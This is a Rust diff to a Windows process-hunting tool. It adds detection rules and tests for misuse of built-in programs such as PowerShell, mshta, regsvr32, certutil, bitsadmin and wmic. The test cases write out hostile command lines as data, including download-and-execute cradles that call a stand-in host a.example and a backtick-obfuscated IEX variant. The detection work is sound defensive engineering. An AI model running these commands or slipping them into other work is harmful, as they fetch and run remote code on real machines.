@@ -64,6 +64,16 @@ mod flags {
     // TaskHostW flags
     pub const TASKHOSTW_WRONG_PATH: &str = "TaskHostW should run from System32";
     pub const TASKHOSTW_WRONG_PARENT: &str = "TaskHostW parent should be svchost.exe";
+
+    // Suspicious commands
+    pub const POWERSHELL_ENCODED: &str = "PowerShell runs an encoded command";
+    pub const POWERSHELL_DOWNLOAD: &str = "PowerShell downloads and runs code";
+    pub const MSHTA_SCRIPT: &str = "MSHTA runs a script from the web or the command line";
+    pub const REGSVR32_SCRIPT: &str = "Regsvr32 runs a script from the network";
+    pub const RUNDLL32_SCRIPT: &str = "Rundll32 runs a script from the command line";
+    pub const CERTUTIL_DOWNLOAD: &str = "Certutil downloads a file";
+    pub const BITSADMIN_DOWNLOAD: &str = "BITSAdmin transfers a file";
+    pub const WMIC_SCRIPT: &str = "WMIC runs a script from the network";
 }
 
 /// The Windows folder of this computer in lower case, such as `c:\windows`
@@ -167,7 +177,7 @@ pub fn run_huntevil_checks(process_list: Vec<ProcessData>) -> Vec<ProcessData> {
 fn check_process(pdata: &ProcessData) -> Vec<String> {
     let ctx = ProcessContext::new(pdata);
 
-    match ctx.pname_lower.as_ref() {
+    let mut flags = match ctx.pname_lower.as_ref() {
         "system" => check_system_process(&ctx),
         "smss.exe" => check_smss_process(&ctx),
         "csrss.exe" => check_csrss_process(&ctx),
@@ -181,7 +191,124 @@ fn check_process(pdata: &ProcessData) -> Vec<String> {
         "runtimebroker.exe" => check_runtimebroker_process(&ctx),
         "taskhostw.exe" => check_taskhostw_process(&ctx),
         name => check_lookalike(name),
+    };
+    if let Some(flag) = check_command(&ctx.pname_lower, &pdata.cmdline.to_lowercase()) {
+        push_flag(&mut flags, flag);
     }
+    flags
+}
+
+/// Check for Windows programs that are often misused to download or run code. Name and command
+/// line are in lower case.
+fn check_command(name: &str, command: &str) -> Option<&'static str> {
+    let has = |parts: &[&str]| parts.iter().any(|part| command.contains(part));
+    // An option such as /transfer, which can also start with a hyphen
+    let has_option = |name: &str| {
+        arguments(command).any(|argument| argument.strip_prefix(['/', '-']) == Some(name))
+    };
+    let has_url = has(&["http://", "https://", "ftp://"]);
+
+    match name {
+        "powershell.exe" | "pwsh.exe" => {
+            if has_encoded_command(command) {
+                Some(flags::POWERSHELL_ENCODED)
+            } else if downloads_and_runs(command) {
+                Some(flags::POWERSHELL_DOWNLOAD)
+            } else {
+                None
+            }
+        }
+        "mshta.exe" => {
+            has(&["http:", "https:", "javascript:", "vbscript:"]).then_some(flags::MSHTA_SCRIPT)
+        }
+        "regsvr32.exe" => has_network_value(command, "i:").then_some(flags::REGSVR32_SCRIPT),
+        "rundll32.exe" => has(&["javascript:", "vbscript:"]).then_some(flags::RUNDLL32_SCRIPT),
+        "certutil.exe" => (has_url && (has_option("urlcache") || has_option("verifyctl")))
+            .then_some(flags::CERTUTIL_DOWNLOAD),
+        "bitsadmin.exe" => (has_url && (has_option("transfer") || has_option("addfile")))
+            .then_some(flags::BITSADMIN_DOWNLOAD),
+        "wmic.exe" => has_network_value(command, "format:").then_some(flags::WMIC_SCRIPT),
+        _ => None,
+    }
+}
+
+/// The parts of a command line between spaces, without quotes around them
+fn arguments(command: &str) -> impl Iterator<Item = &str> {
+    command
+        .split_whitespace()
+        .map(|argument| argument.trim_matches(['"', '\'']))
+}
+
+/// Whether an option such as `/i:` has a web address or a network folder as its value
+fn has_network_value(command: &str, option: &str) -> bool {
+    arguments(command)
+        .filter_map(|argument| argument.strip_prefix(['/', '-'])?.strip_prefix(option))
+        .map(|value| value.trim_start_matches(['"', '\'']))
+        .any(|value| {
+            ["http:", "https:", "ftp:", "\\\\"]
+                .iter()
+                .any(|start| value.starts_with(start))
+        })
+}
+
+/// Whether PowerShell gets its command in Base64. All options can be shortened, so this is
+/// also `-enc` or `-e`.
+fn has_encoded_command(command: &str) -> bool {
+    let mut arguments = arguments(command);
+    while let Some(argument) = arguments.next() {
+        // PowerShell takes long dashes for hyphens
+        let Some(option) = argument.strip_prefix(['-', '/', '\u{2013}', '\u{2014}', '\u{2015}'])
+        else {
+            if argument.ends_with(".ps1") {
+                return false; // the rest belongs to this script
+            }
+            continue;
+        };
+        if option.is_empty() {
+            continue;
+        }
+        if "file".starts_with(option) || "command".starts_with(option) {
+            return false; // the rest belongs to this script or command
+        }
+        if "encodedcommand".starts_with(option) || option == "ec" {
+            return arguments.next().is_some_and(is_base64);
+        }
+    }
+    false
+}
+
+/// Whether a text looks like Base64. Encoded commands have two bytes for each character, so
+/// even the shortest ones have some length.
+fn is_base64(text: &str) -> bool {
+    let digits = text.trim_end_matches('=');
+    text.len() >= 8
+        && text.len() - digits.len() <= 2
+        && digits
+            .bytes()
+            .all(|byte| byte.is_ascii_alphanumeric() || byte == b'+' || byte == b'/')
+}
+
+/// Whether a PowerShell command downloads something and runs text as code
+fn downloads_and_runs(command: &str) -> bool {
+    // PowerShell ignores backticks within names, so they can hide them
+    let command = command.replace('`', "");
+    let has_word = |words: &[&str]| {
+        command
+            .split(|c: char| !c.is_alphanumeric() && c != '-')
+            .any(|word| words.contains(&word))
+    };
+    has_word(&["iex", "invoke-expression"])
+        && has_word(&[
+            "curl",
+            "downloaddata",
+            "downloadfile",
+            "downloadstring",
+            "invoke-restmethod",
+            "invoke-webrequest",
+            "irm",
+            "iwr",
+            "wget",
+        ])
 }
 
 /// Windows programs whose names are often imitated
@@ -678,6 +805,139 @@ mod tests {
             "explorer.exe",
             "C:\\Users\\Public\\windows\\explorer.exe"
         ));
+    }
+
+    fn command(pname: &str, cmdline: &str) -> Vec<String> {
+        check_process(&ProcessData {
+            cmdline: cmdline.to_string(),
+            ..process(pname)
+        })
+    }
+
+    #[test]
+    fn suspicious_commands_are_flagged() {
+        for (name, cmdline, flag) in [
+            (
+                "powershell.exe",
+                r"powershell -enc ZABpAHIA",
+                flags::POWERSHELL_ENCODED,
+            ),
+            (
+                "PowerShell.exe",
+                r#""C:\a b\powershell.exe" -NoP -W Hidden -E ZABpAHIAIAAvAHMA"#,
+                flags::POWERSHELL_ENCODED,
+            ),
+            (
+                "pwsh.exe",
+                r#"pwsh -ExecutionPolicy Bypass /EncodedCommand "ZABpAHIAIAAvAA==""#,
+                flags::POWERSHELL_ENCODED,
+            ),
+            (
+                "powershell.exe",
+                "powershell \u{2013}ec ZABpAHIA",
+                flags::POWERSHELL_ENCODED,
+            ),
+            (
+                "powershell.exe",
+                r#"powershell -c "IEX (New-Object Net.WebClient).DownloadString('http://a.example/x')""#,
+                flags::POWERSHELL_DOWNLOAD,
+            ),
+            (
+                "powershell.exe",
+                r"powershell irm a.example|iex",
+                flags::POWERSHELL_DOWNLOAD,
+            ),
+            (
+                "powershell.exe",
+                r"powershell I`EX(i`wr a.example)",
+                flags::POWERSHELL_DOWNLOAD,
+            ),
+            (
+                "mshta.exe",
+                r"mshta https://a.example/x.hta",
+                flags::MSHTA_SCRIPT,
+            ),
+            (
+                "MSHTA.EXE",
+                r#"mshta VBScript:Execute("x")"#,
+                flags::MSHTA_SCRIPT,
+            ),
+            (
+                "regsvr32.exe",
+                r"regsvr32 /s /n /u /i:http://a.example/x.sct scrobj.dll",
+                flags::REGSVR32_SCRIPT,
+            ),
+            (
+                "regsvr32.exe",
+                r#"regsvr32 -i:"\\server\x.sct" scrobj.dll"#,
+                flags::REGSVR32_SCRIPT,
+            ),
+            (
+                "rundll32.exe",
+                r#"rundll32 javascript:"\..\mshtml,RunHTMLApplication""#,
+                flags::RUNDLL32_SCRIPT,
+            ),
+            (
+                "certutil.exe",
+                r"certutil -urlcache -split -f http://a.example/x x.exe",
+                flags::CERTUTIL_DOWNLOAD,
+            ),
+            (
+                "bitsadmin.exe",
+                r"bitsadmin /Transfer job https://a.example/x C:\x.exe",
+                flags::BITSADMIN_DOWNLOAD,
+            ),
+            (
+                "wmic.exe",
+                r#"wmic os get /format:"https://a.example/x.xsl""#,
+                flags::WMIC_SCRIPT,
+            ),
+        ] {
+            assert_eq!(command(name, cmdline), [flag], "{cmdline}");
+        }
+    }
+
+    #[test]
+    fn normal_commands_are_not_flagged() {
+        for (name, cmdline) in [
+            ("powershell.exe", ""),
+            ("powershell.exe", "-"),
+            ("powershell.exe", "powershell -"),
+            (
+                "powershell.exe",
+                r"powershell -ExecutionPolicy RemoteSigned -File C:\x.ps1",
+            ),
+            (
+                "powershell.exe",
+                r"powershell -ep bypass -File x.ps1 -e ZABpAHIA",
+            ),
+            ("powershell.exe", r"powershell C:\x.ps1 -enc ZABpAHIA"),
+            ("powershell.exe", r"powershell -Command tool -e ZABpAHIA"),
+            ("powershell.exe", r"powershell -enc"),
+            ("powershell.exe", r"powershell -enc C:\x.txt"),
+            (
+                "powershell.exe",
+                r"powershell Invoke-WebRequest https://a.example/x -OutFile x",
+            ),
+            ("powershell.exe", r"powershell iex $code"),
+            ("powershell.exe", r"powershell C:\iexplore\curl.ps1"),
+            ("mshta.exe", r"mshta C:\setup\start.hta"),
+            ("regsvr32.exe", r"regsvr32 /s /i:user C:\x.dll"),
+            (
+                "rundll32.exe",
+                r"rundll32 url.dll,FileProtocolHandler https://a.example",
+            ),
+            ("certutil.exe", r"certutil -hashfile x SHA256"),
+            ("certutil.exe", r"certutil -urlcache * delete"),
+            ("bitsadmin.exe", r"bitsadmin /list"),
+            ("wmic.exe", r"wmic os get /format:list"),
+            (
+                "notepad.exe",
+                r"notepad mshta https://a.example -enc ZABpAHIA",
+            ),
+        ] {
+            assert_eq!(command(name, cmdline), Vec::<String>::new(), "{cmdline}");
+        }
     }
 
     #[test]
